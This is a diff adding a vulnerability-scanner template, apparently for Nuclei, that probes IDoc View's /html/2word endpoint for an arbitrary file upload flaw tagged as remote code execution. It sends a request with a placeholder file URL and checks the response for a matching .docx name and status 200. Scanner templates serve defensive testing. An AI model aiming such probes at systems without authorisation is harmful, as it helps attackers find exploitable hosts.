@@ -1,0 +1,24 @@
+id: idocview-2word-fileupload
+info:
+  name: IDoc View /html/2word - Arbitrary File Upload
+  severity: high
+  tags:
+  - idoc
+  - rce
+  - instrusive
+  - file-upload
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/html/2word?url={{file}}'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - '{{md5(file)}}.docx'
+  - type: status
+    status:
+    - 200
